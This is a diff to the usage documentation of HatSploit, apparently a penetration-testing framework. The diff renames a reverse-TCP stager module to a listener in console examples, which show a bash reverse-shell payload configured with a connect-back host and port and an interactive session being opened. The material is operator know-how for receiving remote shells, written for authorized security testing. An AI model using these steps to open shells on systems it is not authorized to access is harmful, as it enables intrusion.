@@ -18,11 +18,11 @@ For learning how to write HatSploit payloads: [[Writing Payloads]]
 For using payload with a module, you should not use the `use` command or something like this, just do `set PAYLOAD <payload>` if the module has a `PAYLOAD` option available (get a list of module options - `show options`).
 
 ```
-(hsf)> use exploit/unix/stager/reverse_tcp
+(hsf)> use auxiliary/multi/listener/reverse_tcp
 [*] Using default payload unix/generic/bash_reverse_tcp...
-(hsf: exploit: Reverse TCP Stager)> show options
+(hsf: exploit: Reverse TCP Listener)> show options
 
-Module Options (exploit/unix/stager/reverse_tcp):
+Module Options (auxiliary/multi/listener/reverse_tcp):
 
     Option     Value                            Required    Description                 
     ------     -----                            --------    -----------                 
@@ -39,7 +39,7 @@ Payload Options (unix/generic/bash_reverse_tcp):
     CBHOST    192.168.1.95    yes         Connect-back host.    
     CBPORT    8888            yes         Connect-back port.    
  
-(hsf: exploit: Reverse TCP Stager)>
+(hsf: exploit: Reverse TCP Listener)>
 ```
 
 As we can see, the module has a pre-configured payload in it - `unix/generic/bash_reverse_tcp`. `unix/generic/bash_reverse_tcp` - a payload that intended to be sent to the target after getting a reverse shell connection.
@@ -58,7 +58,7 @@ Payload Options (unix/generic/bash_reverse_tcp):
 Let's run this module and wait for reverse shell connections after the connection will be accepted, the module will send our configured payload to a target.
 
 ```
-(hsf: exploit: Reverse TCP Stager)> run -j
+(hsf: exploit: Reverse TCP Listener)> run -j
 [*] Running module as a background job...
 [i] Module started as a background job 0.
 [*] Listening on port 8888...
@@ -68,7 +68,7 @@ Let's run this module and wait for reverse shell connections after the connectio
 [*] Listening on port 8888...
 [*] Establishing connection...
 [+] Session 0 opened!
-(hsf: exploit: Reverse TCP Stager)> sessions -i 0
+(hsf: exploit: Reverse TCP Listener)> sessions -i 0
 [*] Interacting with session 0...
 [+] Interactive connection spawned!
 [i] Type commands below.
